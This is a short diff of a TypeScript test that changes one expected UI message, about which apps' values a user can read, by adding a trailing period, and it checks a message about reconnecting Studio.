     const lines = page.inputs!(null as never, false, ({ targetId }) => targetId === "Shop");
     expect(lines.map(({ text }) => text)).toEqual([
-      "That user also runs kitshn there, so Kim can read the values of its apps: Shop and 1 that not everybody here sees",
+      "That user also runs kitshn there, so Kim can read the values of its apps: Shop and 1 that not everybody here sees.",
     ]);
     expect(page.found([]).lost).toContain("until an owner connects Studio again");
   });
